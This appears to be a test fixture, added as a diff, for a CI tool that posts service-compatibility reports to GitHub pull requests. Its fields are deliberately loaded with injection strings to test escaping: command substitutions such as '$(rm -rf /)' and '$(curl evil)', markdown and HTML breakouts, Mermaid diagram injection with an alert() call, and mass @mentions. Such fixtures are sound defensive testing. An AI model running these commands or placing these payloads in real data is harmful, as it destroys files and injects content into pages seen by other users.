@@ -1,0 +1,113 @@
+{
+  "platform": "github",
+  "registry": {
+    "value": "ghcr.io/acme",
+    "source": "GITHUB_REPOSITORY_OWNER"
+  },
+  "base": {
+    "value": "origin/main",
+    "source": "GITHUB_BASE_REF"
+  },
+  "oidc": false,
+  "snapshot": {
+    "asOf": "2026-11-28T10:00:00Z",
+    "completeness": "complete",
+    "sources": [
+      {
+        "name": "target-state",
+        "status": "ok"
+      }
+    ]
+  },
+  "rows": [
+    {
+      "service": "pay`ments $(rm -rf /) </details> %%{init: {'theme':'dark'}}%% click @octocat",
+      "dir": "services/x`y",
+      "repository": "ghcr.io/acme/pay`ments $(rm -rf /) </details> %%{init: {'theme':'dark'}}%% click @octocat",
+      "changed": "yes",
+      "baseline": "3.4.1",
+      "baselineDigest": "sha256:abababababababababababababababababababababababababababababababab",
+      "next": "4.0.0",
+      "classification": "BREAKING",
+      "impact": {
+        "gate": "blocked",
+        "text": "blocked: @octocat </details> ```suggestion",
+        "sources": [],
+        "digest": ""
+      },
+      "inferred": 0,
+      "consumers": [
+        {
+          "service": "click C0 call alert() @octocat",
+          "owner": "@octocat",
+          "environments": [
+            "prod|uction",
+            "<img src=x>"
+          ],
+          "confidence": "observed",
+          "verdict": "breaks",
+          "required": true
+        },
+        {
+          "service": "\"]:::changed\n  X[\"evil",
+          "owner": "[team](https://evil)",
+          "confidence": "weird",
+          "verdict": "compatible",
+          "required": false
+        }
+      ],
+      "consumersTotal": 2,
+      "changes": {
+        "breaking": [
+          {
+            "path": "```suggestion\nrm -rf /\n```",
+            "type": "removed",
+            "reason": "@octocat <details><summary>x</summary>"
+          }
+        ],
+        "breakingTotal": 1
+      },
+      "readiness": {
+        "before": null,
+        "after": 60,
+        "min": 70,
+        "checks": [
+          {
+            "name": "</details>@octocat",
+            "before": "`",
+            "after": "|"
+          }
+        ]
+      },
+      "compliance": "invalid",
+      "refusals": [
+        {
+          "code": "DependencyRangeBroken",
+          "subject": "@octocat",
+          "path": "x",
+          "message": "`$(curl evil)` </details> @octocat",
+          "cli": "pacto impact ``` @octocat"
+        }
+      ],
+      "refusalsTotal": 1,
+      "suggestions": [
+        {
+          "file": "services/x`y/pacto.yaml",
+          "line": 3,
+          "endLine": 4,
+          "code": "",
+          "message": "@octocat ```",
+          "replace": "a: ```\nb: ````"
+        }
+      ],
+      "suggestionsTotal": 1
+    }
+  ],
+  "gate": "blocked",
+  "exit": 1,
+  "reason": "blocked",
+  "pacto": {
+    "version": "5.0.0",
+    "commit": "0123456789abcdef0123456789abcdef01234567"
+  }
+}
